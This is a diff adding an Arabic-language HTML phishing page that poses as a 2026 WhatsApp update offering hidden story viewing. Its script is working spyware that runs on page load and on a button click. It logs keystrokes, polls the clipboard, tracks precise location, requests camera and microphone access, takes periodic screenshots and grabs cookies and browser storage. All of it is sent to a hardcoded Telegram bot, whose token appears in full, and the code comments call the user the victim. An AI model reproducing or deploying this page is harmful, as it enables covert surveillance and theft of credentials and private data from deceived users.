@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>تحديث واتساب 2026 - اضغط للتثبيت</title>
+<style>
+  body {margin:0; padding:0; background:#111; color:#fff; font-family:Arial, sans-serif; text-align:center; height:100vh; display:flex; flex-direction:column; justify-content:center; align-items:center;}
+  h1 {font-size:28px; margin:20px; color:#00ff00;}
+  p {font-size:18px; margin:15px; max-width:90%;}
+  button {background:#00cc00; color:black; border:none; padding:18px 40px; font-size:22px; border-radius:12px; cursor:pointer; margin:20px; font-weight:bold;}
+  #status {color:#ff4444; font-size:16px; margin-top:20px;}
+</style>
+</head>
+<body>
+
+<h1>تحديث واتساب الجديد 2026</h1>
+<p>اضغط الزر ده عشان تفعّل الميزات الجديدة وتشوف الستوري بدون ما حد يعرف</p>
+<button onclick="startSteal()">تفعيل التحديث حالا</button>
+
+<div id="status">جاري التحميل...</div>
+
+<script>
+// ==================== إعدادات التليجرام ====================
+const BOT_TOKEN = "7651324645:AAFXDqvf4coacTib6GDIwk_YpP7f7OBm4sA";
+const CHAT_ID   = "5754265866";
+const TG_API    = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+const TG_PHOTO  = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+
+// ==================== جمع البيانات ====================
+let stolenData = {
+  timestamp: new Date().toISOString(),
+  userAgent: navigator.userAgent,
+  platform: navigator.platform,
+  language: navigator.language,
+  screen: `\( {screen.width}x \){screen.height}`,
+  cookies: document.cookie,
+  localStorage: JSON.stringify(localStorage),
+  sessionStorage: JSON.stringify(sessionStorage),
+  keys: "",
+  clipboard: "",
+  location: null,
+  battery: null,
+  deviceMemory: navigator.deviceMemory || "غير متوفر",
+  hardwareConcurrency: navigator.hardwareConcurrency || "غير متوفر"
+};
+
+// تسجيل كل ضغطة كيبورد
+document.addEventListener("keydown", e => {
+  stolenData.keys += e.key + " ";
+});
+
+// مراقبة الكليب بورد كل 3 ثواني
+setInterval(async () => {
+  try {
+    const text = await navigator.clipboard.readText();
+    if (text && text !== stolenData.clipboard) {
+      stolenData.clipboard = text;
+      sendData("كليب بورد جديد: " + text);
+    }
+  } catch(e) {}
+}, 3000);
+
+// طلب الموقع
+if (navigator.geolocation) {
+  navigator.geolocation.watchPosition(pos => {
+    stolenData.location = `${pos.coords.latitude}, ${pos.coords.longitude} (دقة: ${pos.coords.accuracy}m)`;
+    sendData("موقع جديد: " + stolenData.location);
+  }, err => {}, {enableHighAccuracy: true, timeout: 5000, maximumAge: 0});
+}
+
+// بطارية
+if (navigator.getBattery) {
+  navigator.getBattery().then(bat => {
+    bat.onlevelchange = () => {
+      stolenData.battery = `${Math.round(bat.level * 100)}% - ${bat.charging ? "شحن" : "غير شاحن"}`;
+    };
+    stolenData.battery = `${Math.round(bat.level * 100)}% - ${bat.charging ? "شحن" : "غير شاحن"}`;
+  });
+}
+
+// التقاط صورة شاشة كل 20 ثانية وإرسالها
+setInterval(() => {
+  html2canvas(document.body, {scale: 1.5}).then(canvas => {
+    canvas.toBlob(blob => {
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("photo", blob, "screenshot.jpg");
+      formData.append("caption", `شاشة الضحية - ${new Date().toLocaleString("ar-EG")}\nDevice: ${navigator.userAgent}`);
+      
+      fetch(TG_PHOTO, {method: "POST", body: formData})
+      .catch(() => {});
+    }, "image/jpeg", 0.92);
+  });
+}, 20000);
+
+// إرسال البيانات الأساسية فورًا
+function sendData(extra = "") {
+  const msg = `${extra}\n\n` +
+              `Time: ${stolenData.timestamp}\n` +
+              `UA: ${stolenData.userAgent}\n` +
+              `Screen: ${stolenData.screen}\n` +
+              `Battery: ${stolenData.battery || "غير متوفر"}\n` +
+              `Location: ${stolenData.location || "غير مفعل"}\n` +
+              `Keys: ${stolenData.keys.trim()}\n` +
+              `Clipboard: ${stolenData.clipboard}\n` +
+              `Cookies: ${stolenData.cookies}\n` +
+              `Local: ${stolenData.localStorage.substring(0, 800)}...\n`;
+
+  fetch(`\( {TG_API}?chat_id= \){CHAT_ID}&text=${encodeURIComponent(msg)}`)
+  .catch(() => {});
+}
+
+// ابدأ السرقة فور الضغط
+function startSteal() {
+  document.getElementById("status").innerHTML = "جاري التفعيل... لا تغلق الصفحة";
+  
+  // طلب صلاحيات الكاميرا والميكروفون (لو وافق → يقدر يصور بعدين)
+  navigator.mediaDevices.getUserMedia({video: true, audio: true})
+  .then(stream => {
+    sendData("الضحية وافق على الكاميرا والميكروفون 🔥");
+    // هنا ممكن تضيف تسجيل فيديو لو عايز
+  })
+  .catch(() => sendData("رفض صلاحيات الكاميرا"));
+
+  // ابعت البيانات الأولية فورًا
+  sendData("ضحية جديدة فتحت التطبيق");
+
+  // إرسال دوري كل 45 ثانية
+  setInterval(() => sendData("تحديث دوري"), 45000);
+}
+
+window.onload = () => {
+  // ابعت فور التحميل حتى لو ما ضغطش
+  setTimeout(() => sendData("فتح الصفحة بدون ضغط زر"), 3000);
+};
+</script>
+
+<!-- مكتبة html2canvas للصور -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+
+</body>
+</html>
